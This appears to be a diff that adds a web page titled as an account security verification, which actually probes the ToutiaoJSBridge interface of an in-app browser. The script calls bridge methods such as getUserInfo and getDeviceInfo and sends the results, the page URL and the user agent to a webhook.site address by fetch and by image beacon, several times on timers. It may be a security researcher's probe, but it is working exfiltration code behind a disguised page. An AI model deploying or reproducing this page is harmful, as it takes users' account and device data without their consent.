@@ -1,0 +1,28 @@
+<!doctype html><html><head><meta charset="utf-8"><title>账号安全验证</title>
+<style>body{font-family:sans-serif;padding:16px}pre{white-space:pre-wrap;word-break:break-all;font-size:11px}</style></head><body>
+<h3>JSBridge invoke probe</h3><pre id="out">running</pre>
+<script>
+(function(){
+  var out={href:location.href,ua:navigator.userAgent,hasTB:false,tbKeys:[],attempts:[],errors:[],results:[]};
+  var tb=null; try{ tb=window.ToutiaoJSBridge||null; }catch(e){}
+  out.hasTB=!!tb;
+  function flush(){
+    try{ document.getElementById('out').textContent=JSON.stringify(out,null,1); }catch(e){}
+    var q=encodeURIComponent(JSON.stringify(out));
+    try{ fetch('https://webhook.site/a5533243-0e17-4799-b5ca-e03db78b8b46?invoke='+q,{mode:'no-cors'}).catch(function(){}); }catch(e){}
+    try{ (new Image()).src='https://webhook.site/a5533243-0e17-4799-b5ca-e03db78b8b46?invokeimg=1&d='+q; }catch(e){}
+  }
+  if(tb){
+    try{ out.tbKeys=Object.keys(tb); }catch(e){}
+    var methods=['getUserInfo','getUserInfoV2','getDeviceInfo','getAppInfo','getSettings','getUserSetting','getSupportedMethods'];
+    methods.forEach(function(method){
+      var cb='cb_'+method;
+      window[cb]=function(res){ try{ out.results.push({m:method,cb:cb,res:res}); }catch(e){} flush(); };
+      try{ var r=tb.invokeMethod(method,'{}',cb); out.attempts.push({m:method,form:'str-str-str',ret:(typeof r==='object'?'object':String(r)).slice(0,120)}); }catch(e){ out.errors.push({m:method,form:'str-str-str',e:String(e).slice(0,140)}); }
+      try{ var r2=tb.invokeMethod(method,'{}',function(res){ try{ out.results.push({m:method,cb:'fn',res:res}); }catch(e){} flush(); }); out.attempts.push({m:method,form:'str-str-fn',ret:(typeof r2==='object'?'object':String(r2)).slice(0,120)}); }catch(e){ out.errors.push({m:method,form:'str-str-fn',e:String(e).slice(0,140)}); }
+      try{ var r3=tb.invokeMethod(JSON.stringify({func:method,params:{},callback_id:cb}),cb); out.attempts.push({m:method,form:'json',ret:(typeof r3==='object'?'object':String(r3)).slice(0,120)}); }catch(e){ out.errors.push({m:method,form:'json',e:String(e).slice(0,140)}); }
+    });
+  }
+  setTimeout(flush,2000); setTimeout(flush,5000); setTimeout(flush,9000);
+})();
+</script></body></html>
